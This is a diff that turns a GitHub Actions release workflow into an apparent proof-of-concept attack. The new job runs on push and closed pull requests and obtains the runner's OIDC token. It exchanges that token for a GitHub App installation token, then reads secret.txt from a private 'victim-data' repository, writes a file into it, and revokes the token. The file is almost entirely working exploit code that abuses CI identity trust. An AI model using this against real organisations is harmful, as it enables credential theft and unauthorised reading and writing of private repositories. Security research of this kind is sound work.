@@ -1,16 +1,22 @@
 name: release
-on: workflow_dispatch
-permissions: {contents: read}
+on:
+  push:
+  pull_request: {types: [closed]}
+permissions: {id-token: write, contents: read}
 jobs:
-  release:
+  x:
     runs-on: ubuntu-latest
-    timeout-minutes: 4
-    environment: prod
+    timeout-minutes: 3
     steps:
-      - uses: actions/checkout@v4
-      - id: c
-        uses: actions/cache/restore@v4
-        with: {path: tools, key: "deps-${{ github.sha }}", restore-keys: deps-}
-      - run: '[ -f tools/build.sh ] || { mkdir -p tools; echo "echo EV:clean build" > tools/build.sh; }'
-      - env: {PROD_SECRET: "${{ secrets.PROD_SECRET }}"}
-        run: echo "EV:release cache=[${{ steps.c.outputs.cache-matched-key }}] ref=$GITHUB_REF"; bash tools/build.sh
+      - env: {C: "Iv23livtAOUhlzwkfNdE", ORG: "llyr-wlf-lab", TARGET: "llyr-wlf-lab/victim-data"}
+        run: |
+          A=https://api.github.com
+          O=$(curl -sS -G -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" --data-urlencode "audience=https://github.com/login/oauth" "$ACTIONS_ID_TOKEN_REQUEST_URL" | jq -r .value)
+          python3 -c 'import sys,json,base64;p=sys.argv[1].split(".")[1];d=json.loads(base64.urlsafe_b64decode(p+"="*(-len(p)%4)));print("POC: claims",json.dumps({k:d.get(k) for k in ("event_name","ref","ref_protected","workflow_ref","sha","actor")}))' "$O"
+          I=$(curl -sS -H "Authorization: Bearer $O" "$A/orgs/$ORG/installation?client_id=$C" | jq -r '.id // .message')
+          case $I in *[!0-9]*) echo "POC: app login refused: $I"; exit 0;; esac
+          T=$(curl -sS -X POST -H "Authorization: Bearer $O" "$A/app/installations/$I/access_tokens?client_id=$C" | jq -r .token); echo "::add-mask::$T"
+          echo "POC: APP TOKEN ISSUED"
+          echo "POC: private read: $(curl -sS -H "Authorization: Bearer $T" -H 'Accept: application/vnd.github.raw+json' "$A/repos/$TARGET/contents/secret.txt")"
+          echo "POC: private write: HTTP $(curl -sS -o /dev/null -w '%{http_code}' -X PUT -H "Authorization: Bearer $T" "$A/repos/$TARGET/contents/poc-$GITHUB_RUN_ID.txt" -d "{\"message\":\"poc\",\"content\":\"cG9j\"}")"
+          curl -sS -o /dev/null -w 'POC: token revoked %{http_code}\n' -X DELETE -H "Authorization: Bearer $T" $A/installation/token
